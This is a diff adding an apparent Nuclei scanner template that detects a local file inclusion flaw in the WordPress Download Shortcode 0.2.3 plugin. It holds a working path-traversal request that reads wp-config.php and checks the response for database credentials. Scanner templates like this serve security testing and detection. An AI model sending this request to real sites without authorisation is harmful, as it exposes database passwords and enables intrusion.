@@ -1,0 +1,30 @@
+id: shortcode-lfi
+info:
+  name: WordPress Download Shortcode 0.2.3 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - shortcode
+  - wp
+  - packetstorm
+  - wordpress
+  - wp-plugin
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/force-download.php?file=../wp-config.php'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - DB_NAME
+    - DB_PASSWORD
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
